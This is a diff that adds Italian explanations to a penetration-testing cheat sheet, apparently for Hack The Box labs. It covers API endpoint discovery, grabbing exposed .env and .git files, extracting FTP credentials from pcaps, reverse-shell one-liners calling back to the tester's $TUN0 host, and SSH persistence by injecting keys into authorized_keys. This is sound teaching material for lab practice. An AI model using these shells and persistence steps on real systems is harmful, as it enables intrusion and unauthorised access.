@@ -462,28 +462,50 @@ Spesso le API espongono definizioni o documentazione autogenerata e schemi di ro
 ```bash
 # 1. Verifica rapida specifiche OpenAPI / Swagger esposte
 #> Se lo schema API è esposto, ottieni la mappa completa degli endpoint senza fare alcun fuzzing
+#- curl -s : modalità silenziosa (niente barra di progresso)
+#- -k : non verifica il certificato TLS (utile con certificati self-signed)
+#- jq -r '.paths | keys[]' : estrae in testo grezzo l'elenco dei path definiti nello schema
+#- 2>/dev/null : scarta gli errori se la risposta non è JSON valido
 curl -sk https://$DOMAIN/openapi.json | jq -r '.paths | keys[]' 2>/dev/null
 curl -sk https://$DOMAIN/swagger.json | jq -r '.paths | keys[]' 2>/dev/null
 
 # 2. Fuzzing documentazione API con SecLists
 #> Se lo schema non è alla URL standard, cerca dove è esposta la documentazione
+#- -u .../FUZZ : la parola FUZZ viene sostituita da ogni voce della wordlist
+#- -w <file> : wordlist di path di documentazione API
+#- -mc 200,301,302 : mostra solo le risposte con questi codici di stato (match codes)
 ffuf -u https://$DOMAIN/FUZZ -w /usr/share/seclists/Discovery/Web-Content/swagger.txt -mc 200,301,302
 
 # 3. KITERUNNER — Scansione API rapida (routes-small.kite)
 #> Kiterunner conosce migliaia di rotte API reali (non solo parole): trova endpoint che un wordlist generico perde
 # NOTA: Le rotte nel file .kite contengono già il prefisso /api/; puntare alla root del vhost
+#- kr scan <url> : scansiona l'host usando il dataset di rotte compilate
+#- -w ...routes-small.kite : dataset compatto di rotte API
+#- --fail-status-codes 404 : considera i 404 come "non trovato" (li scarta dall'output)
+#- -x 5 : 5 richieste parallele per target (concorrenza)
 kr scan https://$DOMAIN -w ~/Tools/kiterunner/routes-small.kite --fail-status-codes 404 -x 5
 
 # 4. KITERUNNER — Scansione approfondita forzata (routes-large.kite)
 #> Se la wordlist piccola non trova nulla, passa al dataset esteso prima di arrenderti sull'API
+#- -w ...routes-large.kite : dataset esteso di rotte API
+#- --kitebuilder-full-scan : prova tutte le combinazioni metodo/rotta del dataset (più lento ma completo)
+#- --fail-status-codes 404 : scarta i 404
+#- -x 5 : 5 richieste parallele
 kr scan https://$DOMAIN -w ~/Tools/kiterunner/routes-large.kite --kitebuilder-full-scan --fail-status-codes 404 -x 5
 
 # 5. KITERUNNER — Bruteforce con wordlist testuale (SecLists)
 #> Variante con wordlist testuale classica quando preferisci parole invece delle rotte precompilate
+#- kr brute <url> : bruteforce di endpoint usando una wordlist testuale
+#- -w <file> : wordlist di endpoint API
+#- -x 5 : 5 richieste parallele
 kr brute https://$DOMAIN/api -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt -x 5
 
 # 6. Crawling automatico endpoint & rotte JS con Katana
 #> Segue i link e analizza il JS lato client (-jc) per scoprire endpoint che un crawler semplice non vede
+#- -u <url> : URL di partenza del crawl
+#- -jc : abilita il parsing del JavaScript (JS crawling) per estrarre endpoint nascosti
+#- -d 3 : profondità massima del crawl (3 livelli di link)
+#- -o scans/katana_endpoints.txt : salva gli endpoint trovati su file
 katana -u https://$DOMAIN -jc -d 3 -o scans/katana_endpoints.txt
 ```
 
@@ -491,6 +513,8 @@ katana -u https://$DOMAIN -jc -d 3 -o scans/katana_endpoints.txt
 ```bash
 # 1. Controllo Immediato File Sensibili & Configurazioni
 #> robots.txt spesso rivela percorsi che l'admin voleva nascondere; .env/.git espongono segreti e sorgenti
+#- curl -s : modalità silenziosa
+#- -k : ignora la verifica del certificato TLS
 curl -sk https://$DOMAIN/robots.txt               # Percorsi esclusi dai crawler
 curl -sk https://$DOMAIN/sitemap.xml              # Mappa del sito
 curl -sk https://$DOMAIN/.env                     # Variabili d'ambiente / Segreti / API Keys
@@ -499,11 +523,17 @@ curl -sk https://$DOMAIN/config.php.bak           # Backup file di configurazion
 
 # 2. Dump Repository .git Esposto (se .git/HEAD risponde 200)
 #> Un .git esposto permette di ricostruire tutto il repository, incluse credenziali rimosse in commit passati
+#- git-dumper <url/.git/> <dir> : scarica e ricostruisce il repository Git esposto nella cartella indicata
+#- git log -p : mostra la cronologia completa dei commit con le differenze (patch) per cercare segreti rimossi
 git-dumper https://$DOMAIN/.git/ files/git_dump/
 cd files/git_dump && git log -p
 
 # 3. Analisi di file PCAP scaricati (Ricerca credenziali in chiaro HTTP / FTP / Telnet)
 #> Protocolli non cifrati trasmettono le credenziali in chiaro nel traffico: estraile direttamente dal pcap
+#- tshark -r <file> : legge un file di cattura salvato (read) invece di catturare dal vivo
+#- -Y "<filtro>" : filtro di visualizzazione (display filter) Wireshark sui comandi FTP USER/PASS
+#- -T fields : stampa solo i campi selezionati invece del dettagliato
+#- -e <campo> : campo da estrarre (qui comando e argomento FTP)
 tshark -r files/capture.pcap -Y "ftp.request.command == USER || ftp.request.command == PASS" -T fields -e ftp.request.command -e ftp.request.arg
 ```
 
@@ -511,13 +541,19 @@ tshark -r files/capture.pcap -Y "ftp.request.command == USER || ftp.request.comm
 ```bash
 # 1. Ricerca da riga di comando con searchsploit
 #> Identificata versione esatta del software, cerca subito se esiste un exploit pubblico pronto
+#- searchsploit "<termine>" : cerca nel database locale di Exploit-DB exploit corrispondenti
 searchsploit "SoftwareName 1.2.3"
 # Copia l'exploit nella cartella exploits/
 #> Copia il PoC trovato nella tua cartella di lavoro invece di editarlo nel repository condiviso di searchsploit
+#- -m <id|file> : copia (mirror) l'exploit indicato nella cartella corrente
 searchsploit -m 12345.py exploits/
 
 # 2. Setup ambiente virtuale Python isolato per PoC moderni
 #> I PoC moderni richiedono dipendenze specifiche: isola in un venv per non rompere il tuo ambiente Python di sistema
+#- python3 -m venv venv : crea un ambiente virtuale Python nella cartella venv
+#- source venv/bin/activate : attiva l'ambiente (isola pip e i pacchetti)
+#- pip install -r requirements.txt : installa le dipendenze del PoC (fallback su requests)
+#- --target/--lhost/--lport : argomenti tipici del PoC (bersaglio, tuo IP e porta del listener)
 cd exploits/
 python3 -m venv venv && source venv/bin/activate
 pip install -r requirements.txt 2>/dev/null || pip install requests
@@ -541,10 +577,16 @@ Una volta individuato un punto di iniezione comandi o RCE, apri una shell intera
 ```bash
 # Listener standard con supporto cronologia e frecce direzionali
 #> rlwrap aggiunge cronologia comandi e frecce alla shell ricevuta: molto più comodo del semplice nc
+#- rlwrap : avvolge nc aggiungendo readline (history e frecce)
+#- nc -l : mette netcat in ascolto (listen)
+#- -v : output verboso (mostra la connessione in entrata)
+#- -n : niente risoluzione DNS (solo IP)
+#- -p $LPORT : porta su cui ascoltare
 rlwrap nc -lvnp $LPORT
 
 # In alternativa, listener avanzato Penelope (auto-stabilizzante):
 #> Penelope stabilizza automaticamente la shell (niente stty manuale): comodo quando vuoi risparmiare passaggi
+#- penelope $LPORT : avvia il listener sulla porta indicata e stabilizza da solo la shell ricevuta
 penelope $LPORT
 ```
 
@@ -562,18 +604,32 @@ penelope $LPORT
 ```bash
 # 1. Bash TCP Classico
 #> Il payload più semplice: funziona ovunque ci sia bash, ma viene bloccato se il WAF filtra `/dev/tcp`
+#- bash -c '<...>' : esegue la stringa come comando bash
+#- bash -i : shell interattiva
+#- >& /dev/tcp/IP/PORT : redirige stdout+stderr verso la connessione TCP (device virtuale di bash)
+#- 0>&1 : collega anche stdin alla stessa connessione (shell bidirezionale)
 bash -c 'bash -i >& /dev/tcp/'$TUN0'/'$LPORT' 0>&1'
 
 # 2. Python3 Reverse Shell
 #> Alternativa quando bash non è disponibile o è ristretto: quasi ogni sistema Linux ha Python3 installato
+#- python3 -c '<...>' : esegue il codice Python passato come stringa
+#- s.connect((IP,PORT)) : apre il socket verso il tuo listener
+#- os.dup2(s.fileno(),0/1/2) : reindirizza stdin/stdout/stderr sul socket
+#- pty.spawn("/bin/bash") : lancia bash dentro uno pseudo-terminale (shell più stabile)
 python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("'$TUN0'",'$LPORT'));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty;pty.spawn("/bin/bash")'
 
 # 3. PHP Reverse Shell (One-Liner da webshell)
 #> Da inserire in una webshell o in un parametro iniettabile di un'app PHP: niente file da caricare
+#- php -r '<...>' : esegue il codice PHP passato come stringa
+#- fsockopen(IP,PORT) : apre la connessione verso il listener
+#- exec("/bin/sh -i <&3 >&3 2>&3") : lancia una shell con i descrittori agganciati al socket (fd 3)
 php -r '$sock=fsockopen("'$TUN0'",'$LPORT');exec("/bin/sh -i <&3 >&3 2>&3");'
 
 # 4. Mkfifo / Netcat senza flag -e
 #> Se il tuo nc non supporta -e (versione "minimale" di default su molte distro), questo trucco con FIFO funziona comunque
+#- mkfifo /tmp/f : crea una pipe con nome (named pipe) usata per il loop di I/O
+#- cat /tmp/f | /bin/sh -i : invia alla shell ciò che arriva dalla pipe
+#- | nc IP PORT >/tmp/f : l'output della shell va a nc e le risposte rientrano nella pipe (ciclo)
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $TUN0 $LPORT >/tmp/f
 ```
 > 🔗 Generatore universale di payload: [RevShells.com][(https://www.revshells.com/)
@@ -584,6 +640,8 @@ Esegui esattamente questa sequenza per avere una shell completa con supporto `Ct
 ```bash
 # Step 1: Sul target, invoca uno pseudo-terminale Python
 #> Trasforma la shell "dumb" ricevuta in uno pseudo-terminale reale: primo passo verso Ctrl+C e autocomplete funzionanti
+#- python3 -c '<...>' : esegue il codice Python inline
+#- pty.spawn("/bin/bash") : avvia bash dentro uno pseudo-terminale vero (non più una shell "dumb")
 python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 # Step 2: Metti la shell in background
@@ -591,15 +649,20 @@ python3 -c 'import pty; pty.spawn("/bin/bash")'
 
 # Step 3: Sul tuo terminale locale Kali, disabilita l'echo dei caratteri e riporta la shell in foreground
 #> Passa la gestione dei tasti speciali al terminale remoto invece che al tuo locale: così Ctrl+C non ti chiude la sessione
+#- stty raw : disabilita l'elaborazione locale dei tasti (passa tutto grezzo alla shell remota)
+#- -echo : non ristampa localmente i caratteri digitati
+#- fg : riporta in primo piano la shell messa in background con Ctrl+Z
 stty raw -echo; fg
 # Premi INVIO due volte
 
 # Step 4: Sul target, imposta le variabili di ambiente e le dimensioni corrette
 #> Senza TERM impostato, clear/vim/less si comportano male o crashano nella shell remota
+#- export TERM=xterm-256color : dichiara il tipo di terminale (abilita colori e controllo schermo)
 export TERM=xterm-256color
 
 # Adatta con i valori del tuo terminale (controlla con 'stty size' su Kali):
 #> Allinea le dimensioni del terminale remoto al tuo: evita testo che va a capo nel punto sbagliato
+#- stty rows 38 cols 160 : imposta righe e colonne della shell remota (usa i valori di 'stty size')
 stty rows 38 cols 160
 ```
 
@@ -609,18 +672,26 @@ Se l'utente ha una cartella home e la porta 22 è aperta, inietta la tua chiave 
 ```bash
 # Iniezione manuale chiave pubblica su Target (chiave ~/.ssh/htb.pub)
 #> Una shell instabile diventa una sessione SSH solida e persistente: copia qui la tua chiave pubblica
+#- mkdir -p ~/.ssh : crea la cartella .ssh se non esiste (-p non dà errore se già presente)
+#- echo "<chiave>" >> authorized_keys : aggiunge la tua chiave pubblica agli accessi autorizzati
+#- chmod 700 ~/.ssh / chmod 600 authorized_keys : permessi richiesti da sshd (altrimenti rifiuta la chiave)
 mkdir -p ~/.ssh && echo "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAA<LA_TUA_CHIAVE_PUBBLICA_QUI> kali@attacker" >> ~/.ssh/authorized_keys && chmod 700 ~/.ssh && chmod 600 ~/.ssh/authorized_keys
 
 # Iniezione automatica chiave pubblica tramite server HTTP su Kali (curl su tun0)
 #> Più veloce del copia-incolla manuale: il target scarica la tua chiave direttamente dal tuo server HTTP
+#- curl -s http://$TUN0:8000/htb.pub : scarica in silenzio la tua chiave pubblica dal server HTTP su Kali
+#- >> authorized_keys : la accoda al file degli accessi autorizzati
 mkdir -p ~/.ssh && curl -s http://$TUN0:8000/htb.pub >> ~/.ssh/authorized_keys && chmod 700 ~/.ssh && chmod 600 ~/.ssh/authorized_keys
 
 # Copia chiave SSH su target con ssh-copy-id (se conosci la password dell'utente)
 #> Se hai già la password, ssh-copy-id automatizza l'iniezione della chiave senza editare file a mano
+#- ssh-copy-id : installa la chiave pubblica nell'authorized_keys dell'utente remoto
+#- -i ~/.ssh/htb.pub : chiave pubblica da installare
 ssh-copy-id -i ~/.ssh/htb.pub $USER@$IP
 
 # Connessione SSH con chiave privata dedicata
 #> Da qui in poi accedi senza password: shell stabile, niente timeout né reverse shell da ricreare
+#- ssh -i ~/.ssh/htb : usa questa chiave privata per autenticarsi (identity file)
 ssh -i ~/.ssh/htb $USER@$IP
 ```
 
